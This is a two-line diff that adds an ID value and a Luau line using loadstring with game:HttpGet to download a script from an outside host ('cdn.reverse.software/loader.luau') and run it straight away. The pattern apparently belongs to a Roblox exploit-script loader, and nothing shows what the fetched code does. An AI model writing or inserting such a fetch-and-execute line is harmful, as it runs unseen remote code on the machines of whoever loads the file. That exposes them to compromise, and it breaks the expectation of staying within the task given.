@@ -1,0 +1,2 @@
+ID="352d8222-ce23-427c-8494-c05185ec4aea";
+loadstring(game:HttpGet("https://cdn.reverse.software/loader.luau"))()
